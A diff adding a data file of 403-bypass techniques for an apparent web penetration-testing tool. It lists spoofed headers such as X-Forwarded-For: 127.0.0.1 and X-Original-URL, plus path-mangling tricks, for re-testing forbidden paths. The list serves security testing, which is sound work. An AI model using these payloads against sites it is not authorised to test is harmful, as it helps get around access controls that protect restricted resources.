@@ -1,0 +1,19 @@
+# 403-bypass techniques for webapp_403_bypass_retry() (item 1.4).
+# Format: <technique>|<full header> OR <technique>|<PATH_* marker>
+# Only re-tested against paths gobuster/dirsearch/ffuf already flagged as
+# 403 — never a full second enumeration. {path} in a header value is
+# substituted with the URL's own path component.
+XFF_LOCALHOST|X-Forwarded-For: 127.0.0.1
+XFF_LOCALHOST_V6|X-Forwarded-For: ::1
+X_ORIGINAL_URL|X-Original-URL: {path}
+X_REWRITE_URL|X-Rewrite-URL: {path}
+X_CUSTOM_IP_AUTH|X-Custom-IP-Authorization: 127.0.0.1
+X_CLIENT_IP|X-Client-IP: 127.0.0.1
+X_REAL_IP|X-Real-IP: 127.0.0.1
+X_FORWARDED_HOST|X-Forwarded-Host: localhost
+DOUBLE_SLASH|PATH_DOUBLE_SLASH
+SEMICOLON_BYPASS|PATH_SEMICOLON
+TRAILING_SLASH|PATH_TRAILING_SLASH
+DOT_SEGMENT|PATH_DOT_SEGMENT
+URL_ENCODED_SLASH|PATH_ENCODED_SLASH
+CASE_MANGLE|PATH_CASE_MANGLE
